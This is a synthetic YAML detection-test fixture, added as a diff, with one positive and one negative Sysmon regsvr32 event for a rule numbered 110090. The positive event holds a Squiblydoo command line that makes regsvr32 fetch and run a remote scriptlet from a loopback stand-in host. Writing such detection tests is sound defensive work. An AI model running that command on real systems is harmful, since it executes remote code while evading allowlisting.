@@ -1,0 +1,24 @@
+df_id: W10
+provenance: synthetic (authored)
+positive:
+  - note: regsvr32 remote scriptlet (Squiblydoo)
+    log_format: eventchannel
+    location: EventChannel
+    event:
+      win:
+        system: {channel: 'Microsoft-Windows-Sysmon/Operational', eventID: '1'}
+        eventdata:
+          image: 'C:\Windows\System32\regsvr32.exe'
+          commandLine: 'regsvr32.exe /s /n /u /i:http://127.0.0.1/df.sct scrobj.dll'
+    expect_rule_id: 110090
+negative:
+  - note: regsvr32 registering a local DLL (benign)
+    log_format: eventchannel
+    location: EventChannel
+    event:
+      win:
+        system: {channel: 'Microsoft-Windows-Sysmon/Operational', eventID: '1'}
+        eventdata:
+          image: 'C:\Windows\System32\regsvr32.exe'
+          commandLine: 'regsvr32.exe /s C:\Program Files\App\plugin.dll'
+    expect_rule_id: null
